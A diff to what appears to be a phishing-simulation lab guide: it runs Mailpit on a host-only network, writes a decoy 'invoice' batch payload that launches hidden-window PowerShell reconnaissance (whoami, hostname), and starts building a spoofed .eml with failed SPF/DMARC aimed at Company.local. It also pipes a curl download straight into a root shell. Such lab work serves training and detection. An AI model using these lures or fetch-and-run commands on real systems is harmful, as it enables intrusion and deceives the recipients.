@@ -30,8 +30,7 @@ Run **Mailpit** on Kali to act as an isolated internal mail server and webmail c
 sudo sh < <(curl -sL https://githubusercontent.com)
 
 # Bind SMTP (1025) and Web UI (8025) to the Host-Only interface
-mailpit --smtp 192.168.56.101:1025 --listen 192.168.56.101:8025 &
-Use code with caution.
+nohup mailpit --smtp 192.168.56.101:1025 --listen 192.168.56.101:8025 > ~/mailpit.log 2>&1 &
 
 Build the Simulated Payload & .eml File
 
@@ -45,7 +44,7 @@ powershell.exe -NoProfile -WindowStyle Hidden -Command "whoami; hostname; Resolv
 echo Invoice document failed to render. Please contact IT Support.
 pause
 EOF
-Use code with caution.
+
 Generate a raw .eml phishing message targeting Company.local with mismatched From / Return-Path headers, failed SPF/DMARC authentication results, and the Base64-encoded attachment:
 bash
 python3 - << 'EOF'
